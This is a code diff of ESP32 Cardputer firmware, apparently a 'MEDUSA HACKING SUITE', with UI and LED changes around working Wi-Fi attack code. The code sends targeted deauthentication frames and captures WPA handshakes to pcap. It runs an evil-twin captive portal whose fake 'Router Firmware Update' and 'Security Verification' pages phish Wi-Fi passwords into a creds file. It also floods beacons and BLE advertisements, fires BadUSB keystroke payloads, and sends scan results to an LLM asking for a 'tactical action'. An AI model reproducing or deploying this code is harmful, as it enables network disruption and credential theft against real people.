@@ -37,7 +37,6 @@
 #define GROVE_SCL_PIN 1
 #define RGB_LED_PIN 21
 
-// --- GLOBALS & PERIPHERALS REQUIRED BY BRIDGE & JOBS ---
 BleKeyboard bleKeyboard("Cardputer-HID", "M5Stack", 100);
 bool bleHidStarted = false;
 
@@ -46,17 +45,6 @@ void enableBleHid() {
         bleKeyboard.begin();
         bleHidStarted = true;
     }
-}
-
-bool keyExit() {
-    M5Cardputer.update();
-    if (M5Cardputer.Keyboard.isChange() && M5Cardputer.Keyboard.isPressed()) {
-        auto status = M5Cardputer.Keyboard.keysState();
-        for (auto c : status.word) {
-            if (c == '`') return true;
-        }
-    }
-    return false;
 }
 
 IRsend irsend(IR_TX_PIN);
@@ -70,7 +58,6 @@ extern WebServer server;
 WebServer slaveServer(5001);
 DNSServer dnsServer;
 
-// --- DISPLAY & THEME ENGINE ---
 int gRotation = 1, gW = 240, gH = 135;
 int themeIndex = 0;
 int screenBrightness = 180;
@@ -78,6 +65,10 @@ uint16_t C_BG = 0x0000, C_PRIMARY = 0x07E8, C_BRIGHT = 0x07E0, C_DARKBG = 0x0180
 #define C_YELLOW 0xFFE0
 #define C_RED 0xF800
 #define C_CYAN 0x07FF
+
+// Control estricto de estado del LED RGB para evitar parpadeos o encendido continuo
+int lastLedR = -1, lastLedG = -1, lastLedB = -1;
+unsigned long lastRKeyPressMs = 0;
 
 void applyTheme(int idx, bool save = true) {
     themeIndex = idx % 3;
@@ -92,91 +83,100 @@ void applyTheme(int idx, bool save = true) {
 }
 
 void setRgbLed(uint8_t r, uint8_t g, uint8_t b) {
+    if ((int)r == lastLedR && (int)g == lastLedG && (int)b == lastLedB) return;
+    lastLedR = r; lastLedG = g; lastLedB = b;
     neopixelWrite(RGB_LED_PIN, r, g, b);
+    if (r == 0 && g == 0 && b == 0) {
+        delayMicroseconds(60);
+        digitalWrite(RGB_LED_PIN, LOW);
+    }
 }
 
+void applyRotation(int r, bool save = true) {
+    gRotation = ((r % 4) + 4) % 4;
+    M5Cardputer.Display.setRotation(gRotation);
+    gW = M5Cardputer.Display.width(); 
+    gH = M5Cardputer.Display.height();
+    if (save) prefs.putInt("rotation", gRotation);
+}
+
+bool keyExit() {
+    M5Cardputer.update();
+    if (M5Cardputer.Keyboard.isChange() && M5Cardputer.Keyboard.isPressed()) {
+        auto status = M5Cardputer.Keyboard.keysState();
+        for (auto c : status.word) {
+            if (c == '`' || c == 0x1B) return true;
+        }
+    }
+    return false;
+}
+
+// MEDUSA ALINEADA CORRECTAMENTE CON LA ORIENTACIÓN DEL MENÚ
 void drawCyberMedusaIcon(int cx, int cy, float scale, float t) {
     uint16_t vCol = C_PRIMARY;
     uint16_t bCol = C_BRIGHT;
     uint16_t eyeCol = C_RED;
 
-    int baseY[3] = {-14, -2, 10};
-    for (int s = 0; s < 3; s++) {
-        float ph = t + s * 1.2f;
-        int x0 = cx - (int)(12 * scale);
-        int y0 = cy + (int)(baseY[s] * scale);
-        int x1 = cx - (int)((24 + sin(ph) * 4) * scale);
-        int y1 = y0 - (int)((6 - cos(ph) * 4) * scale);
-        int x2 = cx - (int)((35 + cos(ph * 1.3f) * 4) * scale);
-        int y2 = y0 + (int)((4 + sin(ph * 1.3f) * 5) * scale);
-        int hx = cx - (int)((43 + sin(ph * 1.5f) * 3) * scale);
-        int hy = y2 - (int)(3 * scale);
+    // Torso/hombros abajo
+    int thW = (int)(18 * scale);
+    int thH = (int)(11 * scale);
+    M5Cardputer.Display.fillTriangle(cx - thW, cy + thH + 8, cx + thW, cy + thH + 8, cx, cy + (int)(3 * scale), C_DARKBG);
+    M5Cardputer.Display.drawTriangle(cx - thW, cy + thH + 8, cx + thW, cy + thH + 8, cx, cy + (int)(3 * scale), vCol);
 
-        M5Cardputer.Display.drawLine(x0, y0, x1, y1, vCol);
-        M5Cardputer.Display.drawLine(x1, y1, x2, y2, bCol);
-        M5Cardputer.Display.drawLine(x2, y2, hx, hy, vCol);
-        M5Cardputer.Display.fillTriangle(hx, hy - (int)(2 * scale), hx, hy + (int)(2 * scale), hx - (int)(5 * scale), hy, bCol);
+    // Cabeza central
+    int rx = (int)(12 * scale);
+    int ry = (int)(16 * scale);
+    M5Cardputer.Display.fillEllipse(cx, cy, rx, ry, C_DARKBG);
+    M5Cardputer.Display.drawEllipse(cx, cy, rx, ry, bCol);
+    M5Cardputer.Display.drawLine(cx - (int)(7 * scale), cy + (int)(10 * scale), cx, cy + (int)(16 * scale), bCol);
+    M5Cardputer.Display.drawLine(cx + (int)(7 * scale), cy + (int)(10 * scale), cx, cy + (int)(16 * scale), bCol);
+
+    // Ojos rojos cibernéticos
+    M5Cardputer.Display.fillTriangle(cx - (int)(8 * scale), cy - (int)(3 * scale), cx - (int)(3 * scale), cy - (int)(1 * scale), cx - (int)(6 * scale), cy + (int)(2 * scale), eyeCol);
+    M5Cardputer.Display.fillTriangle(cx + (int)(8 * scale), cy - (int)(3 * scale), cx + (int)(3 * scale), cy - (int)(1 * scale), cx + (int)(6 * scale), cy + (int)(2 * scale), eyeCol);
+
+    // Serpientes radiales hacia arriba
+    for (int s = -4; s <= 4; s++) {
+        float angle = s * 0.38f + sin(t * 1.2f + s) * 0.25f;
+        int startX = cx + (int)(s * 3.2f * scale);
+        int startY = cy - (int)(13 * scale);
+        int midX = startX + (int)(sin(angle) * 16 * scale);
+        int midY = startY - (int)(11 * scale + cos(abs(s)) * 5 * scale);
+        int endX = midX + (int)(cos(t * 2.2f + s) * 7 * scale);
+        int endY = midY - (int)(7 * scale);
+
+        M5Cardputer.Display.drawLine(startX, startY, midX, midY, vCol);
+        M5Cardputer.Display.drawLine(midX, midY, endX, endY, bCol);
+        M5Cardputer.Display.fillCircle(endX, endY, max(1, (int)(2.0f * scale)), bCol);
     }
-
-    for (int c = 0; c < 3; c++) {
-        int y0 = cy + (int)(baseY[c] * scale);
-        int x1 = cx + (int)(22 * scale);
-        int x2 = cx + (int)(34 * scale);
-        int y2 = y0 + (int)((c - 1) * 7 * scale);
-        M5Cardputer.Display.drawLine(cx + (int)(12 * scale), y0, x1, y0, vCol);
-        M5Cardputer.Display.drawLine(x1, y0, x2, y2, bCol);
-        M5Cardputer.Display.drawCircle(x2 + (int)(3 * scale), y2, max(2, (int)(2.5f * scale)), bCol);
-        if (((int)(t * 3) + c) % 2 == 0) {
-            M5Cardputer.Display.fillCircle(x2 + (int)(3 * scale), y2, max(1, (int)(1.5f * scale)), vCol);
-        }
-    }
-
-    int rx = (int)(14 * scale);
-    int ry = (int)(17 * scale);
-    M5Cardputer.Display.fillEllipse(cx, cy - (int)(2 * scale), rx, ry, C_DARKBG);
-    M5Cardputer.Display.drawEllipse(cx, cy - (int)(2 * scale), rx, ry, bCol);
-    M5Cardputer.Display.fillTriangle(cx - (int)(11 * scale), cy + (int)(5 * scale), cx + (int)(11 * scale), cy + (int)(5 * scale), cx, cy + (int)(19 * scale), C_DARKBG);
-    M5Cardputer.Display.drawLine(cx - (int)(11 * scale), cy + (int)(5 * scale), cx, cy + (int)(19 * scale), bCol);
-    M5Cardputer.Display.drawLine(cx + (int)(11 * scale), cy + (int)(5 * scale), cx, cy + (int)(19 * scale), vCol);
-    M5Cardputer.Display.drawLine(cx, cy - ry, cx, cy + (int)(18 * scale), vCol);
-
-    int lx = (int)(sin(t * 0.9f) * 1.5f * scale);
-    M5Cardputer.Display.fillTriangle(cx - (int)(9 * scale), cy - (int)(5 * scale), cx - (int)(3 * scale), cy - (int)(3 * scale), cx - (int)(6 * scale), cy - (int)(1 * scale), eyeCol);
-    M5Cardputer.Display.fillTriangle(cx + (int)(9 * scale), cy - (int)(5 * scale), cx + (int)(3 * scale), cy - (int)(3 * scale), cx + (int)(6 * scale), cy - (int)(1 * scale), eyeCol);
-    M5Cardputer.Display.drawPixel(cx - (int)(6 * scale) + lx, cy - (int)(3 * scale), C_BRIGHT);
-    M5Cardputer.Display.drawPixel(cx + (int)(6 * scale) + lx, cy - (int)(3 * scale), C_BRIGHT);
 }
 
 void drawMedusaBootSplash() {
     unsigned long startMs = millis();
-    while (millis() - startMs < 2400) {
+    const char* title = "MEDUSA HACKING SUITE";
+    int textW = strlen(title) * 6;
+    while (millis() - startMs < 2000) {
         float t = millis() * 0.008f;
-        setRgbLed(0, ((int)(t * 4) % 2 == 0) ? 70 : 0, 0);
+        // LED parpadea exclusivamente durante la animación de arranque
+        setRgbLed(0, ((int)(t * 4) % 2 == 0) ? 60 : 0, 0);
         M5Cardputer.Display.fillScreen(C_BG);
-        drawCyberMedusaIcon(gW / 2, 38, 0.95f, t);
+        drawCyberMedusaIcon(gW / 2, (gH / 2) - 6, 1.0f, t);
 
         M5Cardputer.Display.setTextColor(C_BRIGHT, C_BG);
         M5Cardputer.Display.setTextSize(1);
-        M5Cardputer.Display.setCursor((gW - 144) / 2, 78);
-        M5Cardputer.Display.print("MEDUSA HACKING SUITE");
-
-        M5Cardputer.Display.setTextColor(C_PRIMARY, C_BG);
-        M5Cardputer.Display.setTextSize(1);
-        M5Cardputer.Display.setCursor((gW - 84) / 2, 94);
-        M5Cardputer.Display.print("CYBER-OPS v4.0");
+        M5Cardputer.Display.setCursor(max(4, (gW - textW) / 2), gH - 18);
+        M5Cardputer.Display.print(title);
         delay(80);
     }
+    // Apagado garantizado al finalizar la animación
     setRgbLed(0, 0, 0);
 }
 
-
-// --- SYSTEM & NETWORK STATE ---
 bool wifiConnected = false, sdMounted = false, isProcessing = false, slaveModeActive = true;
 bool evilPortalActive = false, beaconFloodActive = false, bleFloodActive = false;
-String savedSSID = "", savedPass = "", serverIP = "192.168.1.100", rpcToken = "CHANGE_ME_TOKEN";
-int serverPort = 5050; // Puerto actualizado a 5050 para coincidir con ia_cli.py
+String savedSSID = "", savedPass = "", serverIP = "192.168.1.100", rpcToken = "CHANGE_ME_RPC_TOKEN";
+int serverPort = 5050;
 
-// --- TARGETED HANDSHAKE & HEURISTIC SNIFFER STATE ---
 bool medusaAutoMode = false;
 bool targetedHsMode = false;
 uint8_t targetBssid[6] = {0};
@@ -187,14 +187,13 @@ uint32_t targetEapolCount = 0;
 unsigned long lastDeauthBurst = 0;
 
 int medusaChannel = 1;
-unsigned long lastChannelHop = 0, lastBeaconTick = 0, lastLedBlink = 0;
+unsigned long lastChannelHop = 0, lastBeaconTick = 0;
 unsigned long dynamicDwellMs = 350;
 uint32_t channelActivityScore[14] = {0};
-bool ledBlinkState = false;
 uint32_t eapolCapturedCount = 0, deauthDetectedCount = 0, networksDiscoveredCount = 0, medusaXP = 0;
 int medusaLevel = 1;
 String agentMood = "IDLE"; 
-String aiDecisionNote = "Esperando inicio...";
+String aiDecisionNote = "Sistema listo para operaciones...";
 File pcapFile;
 bool pcapOpen = false;
 
@@ -238,7 +237,6 @@ std::vector<String> currentSubMenu, scannedSSIDs, scannedWifiLabels;
 std::vector<String> portalHtmlFiles, irSavedLabels, irSavedRawLines;
 String lastResponse, inputPrompt, inputBuffer, targetConnectSSID = "", pendingPortalSsid = "";
 
-// --- FORWARD DECLARATIONS ---
 String rpcCall(const String& method, const String& params);
 void hwSetup(); 
 void setupEndpoints(); 
@@ -254,8 +252,8 @@ bool playMp3FromSD(const char* path);
 bool recordMicToSD(const char* path, int seconds);
 String startEvilPortalWithSsid(String customSsid, String customHtml);
 void stopAllRadioAttacks();
+void runMedusaAiCycle();
 
-// --- HEX & IR PROTOCOL HELPERS ---
 size_t hexStringToBytes(const String& hex, uint8_t* outBuf, size_t maxLen) {
     size_t count = 0;
     for (size_t i = 0; i + 1 < hex.length() && count < maxLen; i += 2) {
@@ -282,7 +280,6 @@ decode_type_t parseIrProtocol(String protoStr) {
     return NEC;
 }
 
-// --- PCAP WRITER ---
 void writePcapGlobalHeader(File &f) {
     uint32_t magic = 0xa1b2c3d4, sigfigs = 0, snaplen = 65535, network = 105;
     uint16_t major = 2, minor = 4;
@@ -300,7 +297,6 @@ void writePcapPacket(File &f, const uint8_t* buf, uint32_t len) {
     f.flush();
 }
 
-// --- PROMISCUOUS 802.11 SNIFFER (TARGETED + AUTONOMOUS) ---
 void IRAM_ATTR wifiSnifferCallback(void* buf, wifi_promiscuous_pkt_type_t type) {
     if (type != WIFI_PKT_DATA && type != WIFI_PKT_MGMT) return;
     const wifi_promiscuous_pkt_t *ppkt = (wifi_promiscuous_pkt_t *)buf;
@@ -348,7 +344,7 @@ void IRAM_ATTR wifiSnifferCallback(void* buf, wifi_promiscuous_pkt_type_t type) 
             deauthDetectedCount++;
             channelActivityScore[ch] += 25;
             agentMood = "ALERTA";
-            aiDecisionNote = "Deauth en CH" + String(ch) + " -> Fijando";
+            aiDecisionNote = "Deauth detectado en CH" + String(ch);
         }
     }
 
@@ -361,7 +357,7 @@ void IRAM_ATTR wifiSnifferCallback(void* buf, wifi_promiscuous_pkt_type_t type) 
                 medusaLevel = 1 + (medusaXP / 100);
                 channelActivityScore[ch] += 50;
                 agentMood = "EXCITADO";
-                aiDecisionNote = "EAPOL en CH" + String(ch) + " guardado!";
+                aiDecisionNote = "¡Handshake EAPOL capturado!";
                 if (pcapOpen && pcapFile) writePcapPacket(pcapFile, payload, len);
                 break;
             }
@@ -380,7 +376,6 @@ void sendTargetedDeauthFrame(const uint8_t* bssid) {
     memcpy(&deauthPkt[10], bssid, 6);
     memcpy(&deauthPkt[16], bssid, 6);
     esp_wifi_80211_tx(WIFI_IF_AP, deauthPkt, sizeof(deauthPkt), false);
-    
     deauthPkt[0] = 0xA0;
     esp_wifi_80211_tx(WIFI_IF_AP, deauthPkt, sizeof(deauthPkt), false);
 }
@@ -443,7 +438,7 @@ void startMedusaEngine() {
     esp_wifi_set_promiscuous_rx_cb(&wifiSnifferCallback);
     medusaAutoMode = true;
     agentMood = "CAZA";
-    aiDecisionNote = "Escaneo adaptativo activo";
+    aiDecisionNote = "Modo autónomo / Porkchop activo";
 }
 
 void reconnectSavedWifiQuick() {
@@ -451,7 +446,7 @@ void reconnectSavedWifiQuick() {
     WiFi.mode(WIFI_STA);
     WiFi.begin(savedSSID.c_str(), savedPass.c_str());
     unsigned long t = millis();
-    while (WiFi.status() != WL_CONNECTED && millis() - t < 6000) delay(150);
+    while (WiFi.status() != WL_CONNECTED && millis() - t < 4000) delay(150);
     wifiConnected = (WiFi.status() == WL_CONNECTED);
     if (wifiConnected) { MDNS.begin("cardputer"); MDNS.addService("http", "tcp", 5001); }
 }
@@ -503,7 +498,7 @@ void runMedusaAiCycle() {
         String prompt = "[MEDUSA CYBER AGENT] Entorno RF detectado: " + scanSummary +
                         " | EAPOL capturados: " + String(eapolCapturedCount) +
                         " | Mejor objetivo: " + (medusaBestSsid.length() ? medusaBestSsid : "Ninguno") +
-                        ". Analiza brevemente los objetivos y sugiere accion tactica (nativa Cardputer o remota en Mac).";
+                        ". Analiza brevemente los objetivos y sugiere accion tactica.";
         JsonDocument req; req["cmd"] = prompt; req["tts"] = false;
         String payload; serializeJson(req, payload);
         int codeHttp = http.POST(payload);
@@ -537,16 +532,44 @@ void runMedusaAiCycle() {
     lastPorkchopAiSyncMs = millis();
 }
 
+void runMedusaOfflineAutonomousCycle() {
+    esp_wifi_set_promiscuous(false);
+    isProcessing = true;
+    aiDecisionNote = "Offline: Analizando RF local...";
+    drawMedusaDashboard();
+
+    int n = WiFi.scanNetworks(false, true);
+    int bestRssi = -999;
+    medusaBestSsid = "";
+    medusaBestChannel = 1;
+    for (int i = 0; i < n && i < 12; i++) {
+        int rssi = WiFi.RSSI(i);
+        int ch = WiFi.channel(i);
+        if (WiFi.SSID(i).length() && rssi > bestRssi) {
+            bestRssi = rssi;
+            medusaBestSsid = WiFi.SSID(i);
+            medusaBestChannel = ch;
+        }
+    }
+    WiFi.scanDelete();
+
+    isProcessing = false;
+    esp_wifi_set_promiscuous(true);
+    esp_wifi_set_promiscuous_rx_cb(&wifiSnifferCallback);
+    aiDecisionNote = "Objetivo nativo: " + (medusaBestSsid.length() ? medusaBestSsid : "Escaneando canales");
+    lastPorkchopAiSyncMs = millis();
+}
+
 void stopAllRadioAttacks() {
     stopMedusaEngine();
     stopTargetedHandshakeCapture();
     if (beaconFloodActive) { beaconFloodActive = false; WiFi.softAPdisconnect(true); }
     if (evilPortalActive) { evilPortalActive = false; dnsServer.stop(); WiFi.softAPdisconnect(true); }
+    if (bleFloodActive) { bleFloodActive = false; BLEDevice::getAdvertising()->stop(); BLEDevice::deinit(false); }
     agentMood = "IDLE";
     setRgbLed(0, 0, 0);
 }
 
-// --- RAW 802.11 BEACON INJECTION ---
 uint8_t beaconPacket[109] = {
     0x80, 0x00, 0x00, 0x00, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff,
     0xde, 0xad, 0xbe, 0xef, 0x00, 0x01, 0xde, 0xad, 0xbe, 0xef, 0x00, 0x01,
@@ -568,46 +591,20 @@ void sendRandomBeacon() {
     esp_wifi_80211_tx(WIFI_IF_AP, pkt, 38 + slen + sizeof(rates), false);
 }
 
-// --- SMART POWER-SAVING LED CONTROLLER ---
+// SOLO ENCIENDE EL LED CUANDO HAY ATAQUE ACTIVO, AGENTE MEDUSA TRABAJANDO O PROCESAMIENTO
 void updateAgentLedAndMood() {
     bool isWorking = isProcessing || medusaAutoMode || targetedHsMode || evilPortalActive || beaconFloodActive || bleFloodActive;
-    if (!isWorking) {
+    if (isWorking) {
+        setRgbLed(0, 60, 0);
+    } else {
         setRgbLed(0, 0, 0);
-        return;
     }
-    if (millis() - lastLedBlink < 280) return;
-    lastLedBlink = millis();
-    ledBlinkState = !ledBlinkState;
-    setRgbLed(0, ledBlinkState ? 65 : 0, 0);
 }
 
-// --- HELPER FUNCTIONS ---
 int maxCharsForWidth() { int m = (gW - 8) / 6; return m < 8 ? 8 : m; }
 String trunc(const String& s, int mc) { return ((int)s.length() > mc) ? s.substring(0, mc) : s; }
 void setOut(String t) { lastResponse = t; responseScrollLine = 0; st = ST_RESPONSE; drawUI(); }
 
-void applyRotation(int r, bool save = true) {
-    r = ((r % 4) + 4) % 4; gRotation = r;
-    M5Cardputer.Display.setRotation(r);
-    gW = M5Cardputer.Display.width(); gH = M5Cardputer.Display.height();
-    if (save) prefs.putInt("rotation", r);
-}
-
-void autoOrient() {
-    int savedRot = prefs.getInt("rotation", 1);
-    if (savedRot != 1 && savedRot != 3) savedRot = 1;
-    applyRotation(savedRot, true);
-    if (gW < gH) applyRotation(1, true);
-}
-
-String getMoodFace() {
-    if (agentMood == "EXCITADO") return "(^O^)";
-    if (agentMood == "CAZA") return "(o_O)";
-    if (agentMood == "ALERTA") return "(-.-)";
-    return "(-_-)";
-}
-
-// --- AUDIO & ASSISTANT BRIDGE FUNCTIONS ---
 bool playMp3FromSD(const char* path) {
     if (!sdMounted || !SD.exists(path)) return false;
     M5Cardputer.Speaker.setVolume(200);
@@ -674,8 +671,12 @@ bool downloadAndPlayMp3(String audioUrl) {
 void captureAndSendVoice(int sec) { captureAndSendVoice(sec, false); }
 
 void captureAndSendVoice(int sec, bool textOnly) {
-    if (!wifiConnected || !sdMounted) { setOut("Requiere Wi-Fi y microSD."); return; }
-    isProcessing = true; setRgbLed(50, 0, 0); setOut("Grabando voz (" + String(sec) + "s)...");
+    if (!sdMounted) { setOut("Requiere microSD."); return; }
+    if (!wifiConnected) {
+        setOut("[!] Sin Wi-Fi: Modo local offline.");
+        return;
+    }
+    isProcessing = true; setRgbLed(0, 60, 0); setOut("Grabando voz (" + String(sec) + "s)...");
     M5Cardputer.Speaker.tone(1500, 100); delay(120);
     if (!recordMicToSD("/rec.wav", sec)) { setOut("Error en grabacion."); isProcessing = false; setRgbLed(0,0,0); return; }
     M5Cardputer.Speaker.tone(900, 100); setOut("Enviando a ia_cli / 9Router...");
@@ -692,7 +693,7 @@ void captureAndSendVoice(int sec, bool textOnly) {
             setOut(resDoc["response"].is<const char*>() ? resDoc["response"].as<String>() : response);
             if (!textOnly && resDoc["mp3_url"].is<const char*>()) downloadAndPlayMp3(resDoc["mp3_url"].as<String>());
         } else setOut(response);
-    } else setOut("Error HTTP /voice: " + String(httpCode));
+    } else setOut("Error HTTP /voice (" + serverIP + ":" + String(serverPort) + "): " + String(httpCode));
     http.end(); isProcessing = false; setRgbLed(0, 0, 0);
 }
 
@@ -700,12 +701,11 @@ void sendCommandToAssistant(String command) { sendCommandToAssistant(command, tr
 
 void sendCommandToAssistant(String command, bool withTts) {
     if (!wifiConnected) {
-        Serial.println("{\"event\":\"cardputer_cmd\",\"cmd\":\"" + command + "\"}");
-        setOut("USB Serial CMD:\n" + command);
+        setOut("[!] MODO OFFLINE NATIVO:\nComando local simulado:\n> " + command);
         return;
     }
-    isProcessing = true; setRgbLed(50, 0, 0);
-    setOut((withTts ? "[VOZ/IA] " : "[CHAT LIVE] ") + String("Procesando en ia_cli...\n> ") + command);
+    isProcessing = true; setRgbLed(0, 60, 0);
+    setOut((withTts ? "[VOZ/IA] " : "[CHAT LIVE] ") + String("Procesando...\n> ") + command);
     WiFiClient client; HTTPClient http;
     http.begin(client, "http://" + serverIP + ":" + String(serverPort) + "/command");
     http.setTimeout(60000);
@@ -723,11 +723,10 @@ void sendCommandToAssistant(String command, bool withTts) {
             setOut(replyTxt);
             if (withTts && resDoc["mp3_url"].is<const char*>()) downloadAndPlayMp3(resDoc["mp3_url"].as<String>());
         } else setOut(response);
-    } else setOut("Error HTTP (" + String(httpCode) + ")");
+    } else setOut("Error HTTP (" + String(httpCode) + ")\nHost: " + serverIP + ":" + String(serverPort));
     http.end(); isProcessing = false; setRgbLed(0, 0, 0);
 }
 
-// --- UI DRAWING FUNCTIONS ---
 void drawStatusbar() {
     M5Cardputer.Display.fillRect(0, 0, gW, 18, C_DARKBG);
     M5Cardputer.Display.drawLine(0, 17, gW, 17, C_DIM);
@@ -752,7 +751,7 @@ void drawStatusbar() {
         netTag = WiFi.localIP().toString();
     } else {
         statusCol = C_ACCENT;
-        netTag = "OFFLINE/USB";
+        netTag = "OFFLINE/NATIVO";
     }
 
     M5Cardputer.Display.setTextSize(1);
@@ -829,30 +828,30 @@ void drawMedusaDashboard() {
     M5Cardputer.Display.fillScreen(C_BG);
     drawStatusbar();
 
-    drawCyberMedusaIcon(44, 56, 0.82f, millis() * 0.006f);
-    M5Cardputer.Display.drawLine(88, 20, 88, gH - 29, C_DIM);
+    drawCyberMedusaIcon(36, 68, 0.72f, millis() * 0.007f);
+    M5Cardputer.Display.drawLine(74, 20, 74, gH - 29, C_DIM);
 
     M5Cardputer.Display.setTextSize(1);
     M5Cardputer.Display.setTextColor(medusaAutoMode ? C_CYAN : C_BRIGHT, C_BG);
-    M5Cardputer.Display.setCursor(93, 22);
-    M5Cardputer.Display.print(String(medusaAutoMode ? "[AGENT:ON]" : "[STANDBY]") + " L" + String(medusaLevel));
+    M5Cardputer.Display.setCursor(79, 22);
+    M5Cardputer.Display.print(String(medusaAutoMode ? "[TACTICAL:ON]" : "[STANDBY]") + " L" + String(medusaLevel));
 
     M5Cardputer.Display.setTextColor(C_PRIMARY, C_BG);
-    M5Cardputer.Display.setCursor(93, 34);
-    M5Cardputer.Display.print("CH:" + String(medusaChannel) + " EAPOL:" + String(eapolCapturedCount) + " D:" + String(deauthDetectedCount));
+    M5Cardputer.Display.setCursor(79, 34);
+    M5Cardputer.Display.print("CH:" + String(medusaChannel) + " EAP:" + String(eapolCapturedCount) + " D:" + String(deauthDetectedCount));
 
-    M5Cardputer.Display.drawLine(92, 45, gW - 4, 45, C_DIM);
+    M5Cardputer.Display.drawLine(78, 45, gW - 4, 45, C_DIM);
 
     M5Cardputer.Display.setTextColor(C_ACCENT, C_BG);
     String chatPreview = aiDecisionNote;
     for (int row = 0; row < 4; row++) {
-        int startPos = row * 24;
+        int startPos = row * 26;
         if (startPos >= (int)chatPreview.length()) break;
-        M5Cardputer.Display.setCursor(93, 49 + (row * 12));
-        M5Cardputer.Display.print(chatPreview.substring(startPos, min((int)chatPreview.length(), startPos + 24)));
+        M5Cardputer.Display.setCursor(79, 49 + (row * 12));
+        M5Cardputer.Display.print(chatPreview.substring(startPos, min((int)chatPreview.length(), startPos + 26)));
     }
 
-    drawInputBar("[Enter=Agent C=Chat `=Menu]");
+    drawInputBar("[Enter=Toggle C=Chat `=Menu]");
 }
 
 void drawTargetedHandshakeScreen() {
@@ -880,7 +879,6 @@ void drawTargetedHandshakeScreen() {
     drawInputBar("[Enter/` = Guardar y Salir]");
 }
 
-// --- TARGETED HANDSHAKE SCANNER ---
 void scanTargetsForHandshake() {
     stopAllRadioAttacks();
     M5Cardputer.Display.fillScreen(C_BG); drawStatusbar();
@@ -914,7 +912,6 @@ void scanTargetsForHandshake() {
     drawUI();
 }
 
-// --- EVIL PORTAL SD HTML SELECTOR ---
 void ensureDefaultPortalTemplates() {
     if (!sdMounted) return;
     if (!SD.exists("/portals")) SD.mkdir("/portals");
@@ -922,13 +919,6 @@ void ensureDefaultPortalTemplates() {
         File f = SD.open("/portals/default.html", FILE_WRITE);
         if (f) {
             f.print("<html><head><meta name='viewport' content='width=device-width,initial-scale=1'><title>Router Security</title></head><body style='font-family:sans-serif;text-align:center;padding:30px;background:#111;color:#0f0;'><h2>Router Firmware Update</h2><p>Enter Wi-Fi WPA2 Password to continue:</p><form action='/login' method='POST'><input type='password' name='password' style='padding:10px;width:85%;' placeholder='Wi-Fi Password' required><br><br><input type='submit' style='padding:10px 25px;background:#0f0;color:#000;border:none;font-weight:bold;' value='Connect'></form></body></html>");
-            f.close();
-        }
-    }
-    if (!SD.exists("/portals/google_wifi.html")) {
-        File f = SD.open("/portals/google_wifi.html", FILE_WRITE);
-        if (f) {
-            f.print("<html><head><meta name='viewport' content='width=device-width,initial-scale=1'><title>Sign in - Wi-Fi</title></head><body style='font-family:Arial,sans-serif;text-align:center;padding:40px;background:#fff;color:#202124;'><h2 style='color:#1a73e8;'>Sign in to Wi-Fi</h2><p>Session expired. Re-enter network key:</p><form action='/login' method='POST'><input type='password' name='password' style='padding:12px;width:80%;border:1px solid #dadce0;border-radius:4px;' placeholder='Network password' required><br><br><input type='submit' style='padding:10px 24px;background:#1a73e8;color:#fff;border:none;border-radius:4px;font-weight:bold;' value='Next'></form></body></html>");
             f.close();
         }
     }
@@ -976,7 +966,6 @@ String startEvilPortalFromSdTemplate(String customSsid, String htmlFilename) {
     return startEvilPortalWithSsid(customSsid, htmlContent);
 }
 
-// --- IR SD LIBRARY LOADER & REPLAYER ---
 void loadSavedIrCodesFromSD() {
     irSavedLabels.clear();
     irSavedRawLines.clear();
@@ -1023,7 +1012,6 @@ void emitSelectedIrFromList(int idx) {
     drawInputBar("TX OK: " + typeToString(proto) + " 0x" + uint64ToString(code, 16));
 }
 
-// --- SMART AUTONOMOUS EVIL TWIN & CUSTOM EVIL PORTAL ---
 String smartEvilTwinAuto() {
     stopAllRadioAttacks();
     M5Cardputer.Display.fillScreen(C_BG); drawStatusbar();
@@ -1060,7 +1048,7 @@ String startEvilPortalWithSsid(String customSsid, String customHtml) {
     if (customHtml.length() > 10) {
         portalHtml = customHtml;
     } else {
-        portalHtml = "<html><head><meta name='viewport' content='width=device-width,initial-scale=1'><title>" + customSsid + "</title></head><body style='font-family:sans-serif;text-align:center;padding:30px;background:#111;color:#0f0;'><h2>" + customSsid + " - Security Check</h2><p>Enter WPA2 Key to restore connection:</p><form action='/login' method='POST'><input type='password' name='password' style='padding:10px;width:80%;' placeholder='Wi-Fi Password' required><br><br><input type='submit' style='padding:10px 25px;background:#0f0;color:#000;border:none;font-weight:bold;' value='Verify'></form></body></html>";
+        portalHtml = "<html><head><meta name='viewport' content='width=device-width,initial-scale=1'><title>" + customSsid + "</title></head><body style='font-family:sans-serif;text-align:center;padding:30px;background:#111;color:#0f0;'><h2>" + customSsid + " - Security Verification</h2><p>Enter WPA2 Key to access Internet:</p><form action='/login' method='POST'><input type='password' name='password' style='padding:12px;width:85%;border-radius:6px;border:1px solid #0f0;background:#222;color:#fff;' placeholder='Wi-Fi Password' required><br><br><input type='submit' style='padding:12px 30px;background:#0f0;color:#000;border:none;border-radius:6px;font-weight:bold;' value='Connect'></form></body></html>";
     }
 
     server.on("/", HTTP_GET, []() { server.send(200, "text/html", portalHtml); });
@@ -1077,7 +1065,7 @@ String startEvilPortalWithSsid(String customSsid, String customHtml) {
             if (f) { f.println("SSID:" + WiFi.softAPSSID() + " | Pass:" + pass); f.close(); }
         }
         agentMood = "EXCITADO";
-        server.send(200, "text/html", "<html><body style='background:#111;color:#0f0;text-align:center;padding-top:40px;'><h3>Verified. Reconnecting...</h3></body></html>");
+        server.send(200, "text/html", "<html><meta http-equiv='refresh' content='2;url=https://www.google.com'><body style='background:#111;color:#0f0;text-align:center;padding-top:40px;'><h3>Verified. Redirecting to Google...</h3></body></html>");
     });
     server.begin();
     evilPortalActive = true;
@@ -1085,7 +1073,6 @@ String startEvilPortalWithSsid(String customSsid, String customHtml) {
     return "[+] EVIL PORTAL + DNS ACTIVO!\nSSID: " + customSsid + "\nIP: " + apIP.toString() + "\nCreds -> /captures/creds.txt";
 }
 
-// --- OTHER TACTICAL & OSINT TOOLS ---
 String toggleBeaconFlood() {
     beaconFloodActive = !beaconFloodActive;
     if (beaconFloodActive) {
@@ -1125,14 +1112,14 @@ String toggleBleFlood() {
 }
 
 String executeBadUsbPayload(String cmdText) {
-    setRgbLed(50, 0, 0);
+    setRgbLed(0, 60, 0);
     String res = rpcCall("badusb", cmdText);
     setRgbLed(0, 0, 0);
     return "[+] BadUSB BLE HID Ejecutado:\n> " + cmdText + "\n" + res;
 }
 
 String nativeIrCapture() {
-    setRgbLed(45, 35, 0);
+    setRgbLed(0, 60, 0);
     M5Cardputer.Display.fillScreen(C_BG); drawStatusbar();
     M5Cardputer.Display.setTextColor(C_BRIGHT, C_BG);
